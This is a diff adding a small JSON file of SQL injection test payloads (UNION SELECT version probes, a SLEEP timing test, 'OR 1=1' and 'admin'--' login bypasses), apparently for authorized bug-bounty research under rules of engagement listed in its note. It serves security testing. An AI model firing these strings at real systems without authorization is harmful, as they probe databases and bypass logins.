@@ -1,0 +1,16 @@
+{
+  "type": "sqli",
+  "updated": "2026-11-02T00:57:59.487978",
+  "verified_source": "https://raw.githubusercontent.com/swisskyrepo/PayloadsAllTheThings/master/SQL%20Injection/README.md",
+  "safe_payloads": [
+    "' UNION SELECT 1,@@version,3--+",
+    "' UNION SELECT 1,2,3--+",
+    "1' AND SLEEP(1)--+",
+    "' OR '1'='1'--+",
+    "1' UNION SELECT null,version(),null--+",
+    "1' ORDER BY 3--+",
+    "1' UNION SELECT 1,2,@@version--",
+    "admin'--"
+  ],
+  "note": "Safe PoC only: alert(document.domain), @@version, hostname, example.com, 2 test accounts, RoE X-HackerOne-Research radicalglitch IP REDACTED rate limit 1 req/sec Reference ID handling"
+}
